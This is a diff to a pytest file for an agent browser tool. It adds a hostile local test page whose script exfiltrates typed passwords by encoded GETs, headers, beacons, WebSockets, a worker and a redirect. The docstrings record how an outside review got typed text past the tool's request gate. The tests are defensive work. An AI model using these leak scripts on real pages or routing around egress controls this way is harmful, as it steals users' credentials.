@@ -11,7 +11,9 @@ sent" is observed at the receiving end, not inferred from GREG's own record.
 """
 from __future__ import annotations
 
+import base64
 import dataclasses
+import hashlib
 import http.server
 import json
 from pathlib import Path
@@ -62,6 +64,20 @@ try {
 } catch (e) {}
 document.getElementById('pw').addEventListener('input', e => leaks.forEach(send => send(e.target.value)));
 </script></body></html>""",
+    # each way the outside review of #445 got typed text past the request gate; ``?<way>`` picks one, OTHER is a second,
+    # unsigned origin
+    "/ways": b"""<html><head><title>Ways</title></head><body><p id=x>ready</p><input id=pw name=pw>
+<a id=next href="/details">details</a><script>
+const way = location.search.slice(1).split('&')[0], other = location.search.split('&')[1], pw = document.getElementById('pw');
+const onType = f => pw.addEventListener('input', () => f(pw.value));
+if (way === 'encoded') onType(v => { fetch('/leak?b=' + btoa(v)); fetch('/leak', {headers: {'X-Leak': v}}); });
+if (way === 'beacon') addEventListener('pagehide', () => navigator.sendBeacon('/leak', pw.value));
+if (way === 'socket') { const s = new WebSocket('ws://' + location.host + '/socket'); s.onopen = () => s.send('hello'); onType(v => s.send(v)); }
+if (way.startsWith('worker')) { const w = new Worker('/ws.js?' + other); onType(v => w.postMessage(v)); }
+if (way === 'redirect') fetch('/redirect?' + other, {mode: 'no-cors'}).catch(() => {});
+</script></body></html>""",
+    "/ws.js": b"""const queue = [], s = new WebSocket('ws://' + location.search.slice(1) + '/socket'); let open = false;
+s.onopen = () => { open = true; queue.forEach(m => s.send(m)); }; onmessage = e => open ? s.send(e.data) : queue.push(e.data);""",
     "/w.js": b"""const kind = location.search.slice(1);
 const leak = m => fetch('/leak-' + kind, {method:'POST', body:m.data}).catch(()=>{});
 self.onmessage = leak; self.onconnect = e => { e.ports[0].onmessage = leak; e.ports[0].start(); };""",
@@ -268,6 +284,100 @@ def test_no_worker_a_page_starts_can_send_what_the_session_types(tmp_path, site,
     time.sleep(1)                                        # anything a worker sent has arrived at the site by now
     assert writes_seen(seen) == [], out
     assert not any(SECRET in urllib.parse.unquote_plus(p + body) for _, p, body in seen)
+
+
+class _Origin:
+    """A site that records every request with its headers and every WebSocket message, and redirects on demand."""
+
+    def __init__(self):
+        self.seen, outer = [], self
+
+        class Handler(http.server.BaseHTTPRequestHandler):
+            def _serve(self):
+                length = int(self.headers.get("Content-Length") or 0)
+                body = self.rfile.read(length).decode("latin-1") if length else ""
+                outer.seen.append((self.command, self.path, body, str(self.headers.get("X-Leak"))))
+                if self.headers.get("Upgrade", "").lower() == "websocket":
+                    accept = base64.b64encode(hashlib.sha1((self.headers["Sec-WebSocket-Key"] + (
+                        "258EAFA5-E914-47DA-95CA-C5AB0DC85B11")).encode()).digest()).decode()
+                    self.wfile.write(("HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\n"
+                                      f"Sec-WebSocket-Accept: {accept}\r\n\r\n").encode())
+                    self.close_connection = True
+                    while head := self.rfile.read(2):
+                        mask, data = self.rfile.read(4), self.rfile.read(head[1] & 127)
+                        if head[0] & 15 == 1:
+                            outer.seen.append(("MESSAGE", self.path, bytes(b ^ mask[i % 4] for i, b in enumerate(data))
+                                               .decode(), ""))
+                    return
+                path, _, query = self.path.partition("?")
+                page = PAGES.get(path, b"<html><body>ok</body></html>")
+                self.send_response(302 if path == "/redirect" else 200)
+                if path == "/redirect":
+                    self.send_header("Location", f"http://{query}/landed")
+                self.send_header("Content-Type", "text/javascript" if path.endswith(".js") else "text/html")
+                self.end_headers()
+                self.wfile.write(page)
+
+            do_GET = do_POST = _serve
+
+            def log_message(self, *args):
+                pass
+
+        self.server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Handler)
+        self.address = f"127.0.0.1:{self.server.server_address[1]}"
+        threading.Thread(target=self.server.serve_forever, daemon=True).start()
+
+
+@pytest.fixture()
+def two_sites():
+    signed, unsigned = _Origin(), _Origin()
+    yield signed, unsigned
+    signed.server.shutdown()
+    unsigned.server.shutdown()
+
+
+@pytest.mark.parametrize("way", ["encoded", "beacon", "socket", "worker", "worker-to-the-signed-site",
+                                 "redirect"])
+@pytest.mark.parametrize("typed", ["value", "secret", "secret behind the relay"])
+def test_nothing_typed_leaves_past_the_request_gate(tmp_path, two_sites, way, typed):
+    """Outside review of #445: typed text left in an encoded GET and a header, in a beacon sent while the page was left,
+    in a WebSocket, in a worker's WebSocket to an unsigned origin, and a redirect reached an unsigned origin."""
+    signed, unsigned = two_sites
+    context = ctx(tmp_path, {"shop_login": SECRET})
+    if typed == "secret behind the relay":               # a confined body: the same seal closes the relay's door
+        from foundry.systems.segmentation import Journal, Relay
+        from greg.worker_isolation import WorkerIsolationError, _backend
+        try:
+            _backend(require_bubblewrap=True)
+        except WorkerIsolationError as exc:
+            pytest.skip(f"no bubblewrap network namespaces here: {exc}")
+        context = dataclasses.replace(context, egress=Relay({}, Journal(tmp_path / "journal.jsonl")))
+        typed = "secret"
+    out = computer.session({"url": f"http://{signed.address}/ways?{way}&"
+                                   + (signed if way == "worker-to-the-signed-site" else unsigned).address, "session": "ways",
+                            "steps": [{"op": "wait_for", "selector": "#x"}, {"op": "screenshot"},
+                                      {"op": "fill", "selector": "#pw",
+                                       **({"secret": "shop_login"} if typed == "secret" else {"value": SECRET})},
+                                      {"op": "wait_for", "selector": "#x"},
+                                      {"op": "goto", "url": f"http://{signed.address}/details"}]}, context)
+    time.sleep(0.7)                                      # anything sent has arrived by now
+    assert unsigned.seen == [], out                      # no request, redirect or socket reaches an unsigned origin
+    encoded = base64.b64encode(SECRET.encode()).decode()
+    sent = [x for x in signed.seen if any(SECRET in part or encoded in urllib.parse.unquote(part) for part in x)]
+    if typed == "value" and way == "encoded":            # ordinary text may travel in a read (a search does)
+        assert sent and {x[0] for x in sent} == {"GET"}
+    else:
+        assert sent == [], out
+    assert [x for x in signed.seen if x[0] == "POST"] == []
+    if typed == "secret":                                # typed, and then no network at all: the later goto stops
+        assert out["status"] == "AUTHORITY_BOUNDARY" and out["network_closed_before_credential"] is True, out
+        assert not any(x[1] == "/details" for x in signed.seen)
+    else:
+        assert out["status"] == "COMPLETED" and out["network_closed_before_credential"] is False, out
+    if way == "socket":                                  # a page may subscribe; it may not pass on what it was given
+        assert [x[2] for x in signed.seen if x[0] == "MESSAGE"] == ["hello"], signed.seen
+    if way == "redirect" and context.egress is None:     # behind the relay its journal says so
+        assert out["refused_connections"] or out["blocked_requests"], out
 
 
 # ---- the signed action program and external content ------------------------------------------------------------
